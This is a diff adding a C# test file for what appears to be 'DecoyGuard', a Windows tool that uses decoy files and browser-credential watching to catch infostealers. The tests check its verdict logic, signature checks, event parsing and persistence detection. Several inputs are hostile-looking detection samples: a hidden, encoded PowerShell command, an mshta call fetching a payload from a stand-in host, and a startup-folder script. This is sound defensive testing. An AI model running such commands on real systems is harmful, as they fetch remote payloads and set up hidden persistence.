@@ -1,0 +1,195 @@
+using System;
+using System.Collections.Generic;
+using System.IO;
+using System.Linq;
+using DecoyGuard;
+
+class LogicTests {
+    static int passed = 0;
+    static int failed = 0;
+
+    static void Check(string name, bool condition, string detail = "") {
+        if (condition) {
+            passed++;
+            Console.WriteLine("  PASS  " + name);
+        } else {
+            failed++;
+            Console.WriteLine("  FAIL  " + name + (string.IsNullOrEmpty(detail) ? "" : " -> " + detail));
+        }
+    }
+
+    static Folders TestFolders() {
+        return new Folders {
+            Windows = @"C:\Windows",
+            ProgramData = @"C:\ProgramData",
+            ProgramFiles = @"C:\Program Files",
+            ProgramFilesX86 = @"C:\Program Files (x86)",
+            LocalAppData = @"C:\Users\Alice\AppData\Local",
+            AppData = @"C:\Users\Alice\AppData\Roaming",
+            UserProfile = @"C:\Users\Alice"
+        };
+    }
+
+    static void RunPureLogicTests() {
+        Console.WriteLine("[Pure Logic Unit Tests]");
+        Folders f = TestFolders();
+        var decoys = new List<string> { @"C:\Users\Alice\Documents\00_Account_Recovery_Codes.txt" };
+        var chromeLogin = new BrowserWatch { Path = @"C:\Users\Alice\AppData\Local\Google\Chrome\User Data\Default\Login Data", Family = "chrome" };
+        var edgeCookies = new BrowserWatch { Path = @"C:\Users\Alice\AppData\Local\Microsoft\Edge\User Data\Default\Network\Cookies", Family = "edge" };
+        var ffLogins = new BrowserWatch { Path = @"C:\Users\Alice\AppData\Roaming\Mozilla\Firefox\Profiles\abc.default\logins.json", Family = "firefox" };
+        var browsers = new List<BrowserWatch> { chromeLogin, edgeCookies, ffLogins };
+        var trusted = new List<string> { @"C:\Tools\Backup.exe" };
+        var unsigned = new SigInfo { Status = SigStatus.Unsigned };
+        var revoked = new SigInfo { Status = SigStatus.Revoked, Publisher = "BadCorp" };
+        var invalid = new SigInfo { Status = SigStatus.Invalid };
+        var catalog = new SigInfo { Status = SigStatus.CatalogSigned, Publisher = "Microsoft Windows" };
+        var validChrome = new SigInfo { Status = SigStatus.Valid, Publisher = "Google LLC" };
+        var validEdge = new SigInfo { Status = SigStatus.Valid, Publisher = "Microsoft Corporation" };
+        var validOneDrive = new SigInfo { Status = SigStatus.Valid, Publisher = "Microsoft Corporation" };
+        var validFirefox = new SigInfo { Status = SigStatus.Valid, Publisher = "Mozilla Corporation" };
+
+        // Decoy detection
+        var decoyEv = new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\Temp\stealer.exe", Pid = 9001, AccessMask = "0x1" };
+        Check("Decoy alert in alert-only mode", Logic.Decide(decoyEv, decoys, browsers, trusted, unsigned, false, 100, f) == Verdict.Alert);
+        Check("Decoy stop in stop mode", Logic.Decide(decoyEv, decoys, browsers, trusted, unsigned, true, 100, f) == Verdict.Stop);
+        Check("Decoy ignores own PID", Logic.Decide(new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\Program Files\DecoyGuard\DecoyGuard.exe", Pid = 100 }, decoys, browsers, trusted, unsigned, true, 100, f) == Verdict.Ignore);
+        Check("Decoy ignores trusted app", Logic.Decide(new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\Tools\Backup.exe", Pid = 500 }, decoys, browsers, trusted, unsigned, true, 100, f) == Verdict.Ignore);
+        Check("Decoy ignores Defender", Logic.Decide(new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.2400\MsMpEng.exe", Pid = 501 }, decoys, browsers, trusted, catalog, true, 100, f) == Verdict.Ignore);
+
+        // Cloud sync read vs write/delete
+        var odRead = new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\Program Files\Microsoft OneDrive\OneDrive.exe", Pid = 700, AccessMask = "0x1" };
+        var odWrite = new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\Program Files\Microsoft OneDrive\OneDrive.exe", Pid = 700, AccessMask = "0x2" };
+        var odFake = new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\Users\Alice\AppData\Local\OneDrive.exe", Pid = 701, AccessMask = "0x1" };
+        Check("Signed OneDrive read ignored", Logic.Decide(odRead, decoys, browsers, trusted, validOneDrive, true, 100, f) == Verdict.Ignore);
+        Check("Signed OneDrive write stopped", Logic.Decide(odWrite, decoys, browsers, trusted, validOneDrive, true, 100, f) == Verdict.Stop);
+        Check("Unsigned fake OneDrive stopped", Logic.Decide(odFake, decoys, browsers, trusted, unsigned, true, 100, f) == Verdict.Stop);
+
+        // Browser family + signature enforcement
+        Check("Signed Chrome reading Chrome Login Data ignored",
+            Logic.Decide(new FileAccessEvent { File = chromeLogin.Path, ProgramPath = @"C:\Program Files\Google\Chrome\Application\chrome.exe", Pid = 800 }, decoys, browsers, trusted, validChrome, true, 100, f) == Verdict.Ignore);
+        Check("Signed Chrome reading Edge Cookies STOPPED (cross-browser)",
+            Logic.Decide(new FileAccessEvent { File = edgeCookies.Path, ProgramPath = @"C:\Program Files\Google\Chrome\Application\chrome.exe", Pid = 800 }, decoys, browsers, trusted, validChrome, true, 100, f) == Verdict.Stop);
+        Check("Signed Edge reading Edge Cookies ignored",
+            Logic.Decide(new FileAccessEvent { File = edgeCookies.Path, ProgramPath = @"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe", Pid = 801 }, decoys, browsers, trusted, validEdge, true, 100, f) == Verdict.Ignore);
+        Check("Signed Firefox reading Firefox logins.json ignored",
+            Logic.Decide(new FileAccessEvent { File = ffLogins.Path, ProgramPath = @"C:\Program Files\Mozilla Firefox\firefox.exe", Pid = 802 }, decoys, browsers, trusted, validFirefox, true, 100, f) == Verdict.Ignore);
+        Check("Unsigned spoofed brave.exe in LocalAppData STOPPED",
+            Logic.Decide(new FileAccessEvent { File = chromeLogin.Path, ProgramPath = @"C:\Users\Alice\AppData\Local\BraveSoftware\Brave-Browser\Application\brave.exe", Pid = 803 }, decoys, browsers, trusted, unsigned, true, 100, f) == Verdict.Stop);
+        Check("Signed Chrome reading decoy gives Alert (not kill)",
+            Logic.Decide(new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\Program Files\Google\Chrome\Application\chrome.exe", Pid = 804 }, decoys, browsers, trusted, validChrome, true, 100, f) == Verdict.Alert);
+
+        // Windows folder bypasses closed
+        Check("System32 exe is WindowsSystemBin", Logic.IsWindowsSystemBin(@"C:\Windows\System32\cmd.exe", f));
+        Check("C:\\Windows\\Temp exe is NOT WindowsSystemBin", !Logic.IsWindowsSystemBin(@"C:\Windows\Temp\evil.exe", f));
+        Check("C:\\Windows\\Tasks exe is NOT WindowsSystemBin", !Logic.IsWindowsSystemBin(@"C:\Windows\Tasks\evil.exe", f));
+        Check("C:\\Windows\\System32\\Tasks exe is NOT WindowsSystemBin", !Logic.IsWindowsSystemBin(@"C:\Windows\System32\Tasks\evil.exe", f));
+
+        bool odd;
+        string desc;
+        desc = Logic.Describe(@"C:\Windows\Temp\evil.exe", unsigned, f, out odd);
+        Check("Unsigned in Windows\\Temp flagged suspicious", odd, desc);
+        desc = Logic.Describe(@"C:\Windows\System32\fake.exe", unsigned, f, out odd);
+        Check("Unsigned in System32 flagged suspicious", odd, desc);
+        desc = Logic.Describe(@"C:\Windows\System32\notepad.exe", catalog, f, out odd);
+        Check("CatalogSigned in System32 not suspicious", !odd && desc.StartsWith("Windows signed"), desc);
+        desc = Logic.Describe(@"C:\Program Files\Vendor\app.exe", revoked, f, out odd);
+        Check("Revoked signature flagged suspicious", odd && desc.Contains("REVOKED"), desc);
+        desc = Logic.Describe(@"C:\Program Files\Vendor\app.exe", invalid, f, out odd);
+        Check("Invalid signature flagged suspicious", odd && desc.Contains("INVALID"), desc);
+
+        // Critical process protection
+        Check("lsass is critical", Logic.IsCritical(@"C:\Windows\System32\lsass.exe", f));
+        Check("Fake lsass in Temp is NOT critical", !Logic.IsCritical(@"C:\Windows\Temp\lsass.exe", f));
+        Check("Revoked SearchIndexer is NOT ignored (stopped in Stop mode)",
+            Logic.Decide(new FileAccessEvent { File = decoys[0], ProgramPath = @"C:\Windows\System32\SearchIndexer.exe", Pid = 900 }, decoys, browsers, trusted, revoked, true, 100, f) == Verdict.Stop);
+
+        // XML event parsing
+        string sampleXml = "<Event><EventData>"
+            + "<Data Name=\"ProcessId\">0X1A4</Data>"
+            + "<Data Name=\"ObjectName\">\\\\?\\C:\\Users\\Alice\\Documents\\00_Account_Recovery_Codes.txt</Data>"
+            + "<Data Name=\"ProcessName\">C:\\Temp\\foo.exe</Data>"
+            + "<Data Name=\"AccessMask\">0x10001</Data>"
+            + "<Data Name=\"SubjectDomainName\">PC</Data>"
+            + "<Data Name=\"SubjectUserName\">Alice</Data>"
+            + "</EventData></Event>";
+        FileAccessEvent parsed = Logic.ParseEvent(sampleXml);
+        Check("ParseEvent handles uppercase 0X hex PID", parsed != null && parsed.Pid == 420);
+        Check("ParseEvent strips \\\\?\\ prefix", parsed != null && parsed.File == @"C:\Users\Alice\Documents\00_Account_Recovery_Codes.txt");
+        Check("ParseEvent decodes Read/Delete mask", parsed != null && parsed.AccessText == "Read/Delete", parsed != null ? parsed.AccessText : "null");
+        Check("ParseEvent captures SubjectDomain\\User", parsed != null && parsed.UserName == @"PC\Alice");
+        Check("ParseEvent returns null on malformed XML", Logic.ParseEvent("<broken") == null);
+        Check("ParseEvent returns null when fields missing", Logic.ParseEvent("<Event><EventData><Data Name=\"Foo\">Bar</Data></EventData></Event>") == null);
+
+        // Command line & persistence rules
+        Check("ProgramFromCommand handles quoted path with spaces",
+            Logic.ProgramFromCommand("\"C:\\Program Files\\My App\\app.exe\" --tray") == @"C:\Program Files\My App\app.exe");
+        Check("ProgramFromCommand handles .exe in directory name",
+            Logic.ProgramFromCommand(@"C:\Apps\foo.exe.dir\real.exe --flag") == @"C:\Apps\foo.exe.dir\real.exe");
+        Check("ProgramFromCommand handles script path",
+            Logic.ProgramFromCommand(@"C:\Users\Alice\startup.vbs") == @"C:\Users\Alice\startup.vbs");
+        Check("IsSuspiciousCommand detects encoded PowerShell",
+            Logic.IsSuspiciousCommand("powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgA"));
+        Check("IsSuspiciousCommand detects mshta",
+            Logic.IsSuspiciousCommand("mshta.exe http://bad.example/payload.hta"));
+        Check("IsSuspiciousCommand detects .vbs startup script",
+            Logic.IsSuspiciousCommand(@"C:\Users\Alice\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\update.vbs"));
+        Check("IsSuspiciousCommand does not flag normal signed app",
+            !Logic.IsSuspiciousCommand("\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" --no-startup-window"));
+
+        // Network helpers
+        var p1 = new NetRow { Proto = "TCP", State = "Listening", Local = "0.0.0.0", LocalPort = 8080, Path = @"C:\App\srv.exe" };
+        var p2 = new NetRow { Proto = "TCP", State = "Listening", Local = "0.0.0.0", LocalPort = 9090, Path = @"C:\App\srv.exe" };
+        var pUdp = new NetRow { Proto = "UDP", State = "Listening", Local = "0.0.0.0", LocalPort = 5353, Path = @"C:\App\srv.exe" };
+        var pConn = new NetRow { Proto = "TCP", State = "Connecting", Local = "192.168.1.5", Remote = "93.184.216.34", RemotePort = 443 };
+        Check("PortKey distinguishes ports on same binary", Logic.PortKey(p1) != Logic.PortKey(p2));
+        Check("PortKey distinguishes TCP vs UDP same port", Logic.PortKey(p1) != Logic.PortKey(new NetRow { Proto = "UDP", LocalPort = 8080, Path = @"C:\App\srv.exe" }));
+        Check("IsOpenPort includes UDP listening", Logic.IsOpenPort(pUdp));
+        Check("IsOutside includes Connecting state", Logic.IsOutside(pConn));
+
+        // Audit policy parser
+        Check("AuditWasOn detects bit 1 enabled", Logic.AuditWasOn(new[] { "PC,File System,{0CCE921D-69AE-11D9-BED3-505054503030},,,1" }, Win.FileAudit));
+        Check("AuditWasOn detects bit 1+2 (3) enabled", Logic.AuditWasOn(new[] { "PC,File System,{0CCE921D-69AE-11D9-BED3-505054503030},,,3" }, Win.FileAudit));
+        Check("AuditWasOn returns false for failure-only (2)", !Logic.AuditWasOn(new[] { "PC,File System,{0CCE921D-69AE-11D9-BED3-505054503030},,,2" }, Win.FileAudit));
+    }
+
+    static void RunWindowsSmokeTests() {
+        Console.WriteLine();
+        Console.WriteLine("[Read-Only Windows API Smoke Tests]");
+
+        string notepad = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.System), "notepad.exe");
+        SigInfo npSig = Win.CheckSignature(notepad);
+        Check("CheckSignature(notepad.exe) is trusted (" + npSig.Status + ")", npSig.IsTrustedSig, "Status=" + npSig.Status + " Pub=" + npSig.Publisher);
+
+        string exePath = Path.Combine(Environment.CurrentDirectory, "DecoyGuard.exe");
+        if (File.Exists(exePath)) {
+            SigInfo dgSig = Win.CheckSignature(exePath);
+            Check("CheckSignature(DecoyGuard.exe) reports Unsigned", dgSig.Status == SigStatus.Unsigned, "Status=" + dgSig.Status);
+            string hash = Win.Sha256(exePath);
+            Check("Sha256(DecoyGuard.exe) returns 64 hex chars", hash.Length == 64 && hash.All(c => (c >= '0' && c <= '9') || (c >= 'a' && c <= 'f')), hash);
+        } else {
+            Console.WriteLine("  SKIP  DecoyGuard.exe not built yet in current directory");
+        }
+
+        List<NetRow> net = Win.Network();
+        Check("Win.Network() returns TCP and UDP rows", net.Any(r => r.Proto == "TCP") && net.Any(r => r.Proto == "UDP"), "count=" + net.Count);
+
+        List<StartupItem> startup = Win.Startup();
+        Check("Win.Startup() enumerates entries without throwing", startup != null, "count=" + (startup == null ? 0 : startup.Count));
+
+        DefenderInfo def = Win.Defender();
+        Check("Win.Defender() executes without throwing", def != null, "Known=" + def.Known + " On=" + def.On + " Tamper=" + def.Tamper);
+    }
+
+    static int Main() {
+        try {
+            RunPureLogicTests();
+            RunWindowsSmokeTests();
+        } catch (Exception x) {
+            failed++;
+            Console.WriteLine("UNHANDLED EXCEPTION: " + x);
+        }
+        Console.WriteLine();
+        Console.WriteLine("Summary: " + passed + " passed, " + failed + " failed.");
+        return failed == 0 ? 0 : 1;
+    }
+}
